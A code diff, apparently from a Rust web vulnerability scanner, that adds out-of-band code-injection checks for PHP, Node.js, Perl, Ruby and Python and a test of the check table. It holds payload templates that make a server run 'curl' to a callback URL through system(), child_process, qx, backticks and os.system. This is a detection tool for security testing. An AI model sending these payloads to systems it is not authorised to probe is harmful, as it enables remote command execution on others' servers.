@@ -19,12 +19,14 @@ use vane_core::task::CheckScope;
 use vane_core::{InsertionKind, InsertionPoint, Phase};
 
 pub fn all_blind_checks() -> Vec<Box<dyn ActiveCheck>> {
-    vec![
+    let mut checks: Vec<Box<dyn ActiveCheck>> = vec![
         Box::new(SsrfOast),
         Box::new(BlindXxe),
         Box::new(BlindCmdInjection),
         Box::new(Log4ShellJndi),
-    ]
+    ];
+    checks.extend(code_injection_checks());
+    checks
 }
 
 /// One injected probe: payload id, parameter name, and the request/response.
@@ -449,6 +451,153 @@ impl ActiveCheck for Log4ShellJndi {
     }
 }
 
+// ------------------------------------------------- language code injection
+//
+// One table entry per language runtime. Each check mints a single callback
+// per insertion point and sends every syntax template with it; any callback
+// proves the injected expression was executed as code. Phase A3: these are
+// intrusive probes and only run on that tier.
+
+struct CodeInjection {
+    check_id: &'static str,
+    issue_def_id: u32,
+    language: &'static str,
+    templates: &'static [&'static str],
+}
+
+const PHP_CODE_INJECTION: CodeInjection = CodeInjection {
+    check_id: "codeinjection.php",
+    issue_def_id: 1051648,
+    language: "PHP",
+    templates: &[
+        "<?php system('curl {url}'); ?>",
+        "<?php echo shell_exec('curl {url}'); ?>",
+        "<?php $vane=file_get_contents('{url}'); ?>",
+        "system('curl {url}')",
+    ],
+};
+
+const SSJI_CODE_INJECTION: CodeInjection = CodeInjection {
+    check_id: "codeinjection.node",
+    issue_def_id: 1051904,
+    language: "server-side JavaScript",
+    templates: &[
+        "require('child_process').exec('curl {url}')",
+        "process.mainModule.require('child_process').execSync('curl {url}')",
+        "this.constructor.constructor('return process')().mainModule.require('child_process').execSync('curl {url}')",
+    ],
+};
+
+const PERL_CODE_INJECTION: CodeInjection = CodeInjection {
+    check_id: "codeinjection.perl",
+    issue_def_id: 1052160,
+    language: "Perl",
+    templates: &[
+        "open(my $vane, '-|', 'curl {url}');",
+        "qx{{url}}",
+        "system('curl {url}');",
+    ],
+};
+
+const RUBY_CODE_INJECTION: CodeInjection = CodeInjection {
+    check_id: "codeinjection.ruby",
+    issue_def_id: 1052416,
+    language: "Ruby",
+    templates: &["`curl {url}`", "%x(curl {url})", "system('curl {url}')"],
+};
+
+const PYTHON_CODE_INJECTION: CodeInjection = CodeInjection {
+    check_id: "codeinjection.python",
+    issue_def_id: 1052432,
+    language: "Python",
+    templates: &[
+        "__import__('os').system('curl {url}')",
+        "eval(\"__import__('os').system('curl {url}')\")",
+        "__import__('os').popen('curl {url}').read()",
+    ],
+};
+
+fn code_injection_checks() -> Vec<Box<dyn ActiveCheck>> {
+    vec![
+        Box::new(PHP_CODE_INJECTION),
+        Box::new(SSJI_CODE_INJECTION),
+        Box::new(PERL_CODE_INJECTION),
+        Box::new(RUBY_CODE_INJECTION),
+        Box::new(PYTHON_CODE_INJECTION),
+    ]
+}
+
+impl ActiveCheck for CodeInjection {
+    fn id(&self) -> &'static str {
+        self.check_id
+    }
+    fn phase(&self) -> Phase {
+        Phase::A3
+    }
+    fn scope(&self) -> CheckScope {
+        CheckScope::Request
+    }
+    fn issue_def_id(&self) -> u32 {
+        self.issue_def_id
+    }
+    fn uses_oast(&self) -> bool {
+        true
+    }
+
+    fn run<'a>(
+        &'a self,
+        ctx: &'a ActiveCheckContext<'a>,
+    ) -> std::pin::Pin<Box<dyn std::future::Future<Output = Vec<Finding>> + Send + 'a>> {
+        Box::pin(async move {
+            let Some(oast) = ctx.oast else {
+                return vec![];
+            };
+            let base = &ctx.exchange.request;
+            let mut probes = Vec::new();
+
+            for ip in ctx.insertion_points {
+                // A code fragment cannot be a path segment; skip it so raw
+                // spaces and quotes never reach the request line.
+                if ip.kind == InsertionKind::UrlPathFilename {
+                    continue;
+                }
+                let payload = oast.mint(oast_spec(
+                    ctx,
+                    self.issue_def_id,
+                    &ip.name,
+                    format!(
+                        "Injected {} was executed as code by the server.",
+                        self.language
+                    ),
+                ));
+                for template in self.templates {
+                    let value = template.replace("{url}", &payload.url);
+                    let request =
+                        ip.build_request(base, &crate::helpers::encode_splice(ip, &value));
+                    if let Ok(response) = ctx.http.send(request.clone()).await {
+                        probes.push(Probe {
+                            id: payload.id.clone(),
+                            parameter: ip.name.clone(),
+                            exchange: HttpExchange::observed(request, response),
+                        });
+                    }
+                }
+            }
+
+            correlate(
+                ctx,
+                self.issue_def_id,
+                probes,
+                &format!(
+                    "An injected {} expression executed a callback command.",
+                    self.language
+                ),
+            )
+            .await
+        })
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -487,6 +636,32 @@ mod tests {
             crate::helpers::encode_splice(&ip("url", "x"), "plain"),
             b"plain".to_vec()
         );
+    }
+
+    #[test]
+    fn code_injection_table_is_complete() {
+        let checks = code_injection_checks();
+        assert_eq!(checks.len(), 5);
+        let mut ids = std::collections::HashSet::new();
+        for check in &checks {
+            assert!(ids.insert(check.id()), "duplicate check id {}", check.id());
+            assert_eq!(check.phase(), Phase::A3);
+            assert!(check.uses_oast());
+            assert!(!check.issue_def_id().to_string().is_empty());
+        }
+        for engine in [
+            &PHP_CODE_INJECTION,
+            &SSJI_CODE_INJECTION,
+            &PERL_CODE_INJECTION,
+            &RUBY_CODE_INJECTION,
+            &PYTHON_CODE_INJECTION,
+        ] {
+            assert!(
+                engine.templates.iter().all(|t| t.contains("{url}")),
+                "{}: every template must carry the callback URL",
+                engine.check_id
+            );
+        }
     }
 
     #[test]
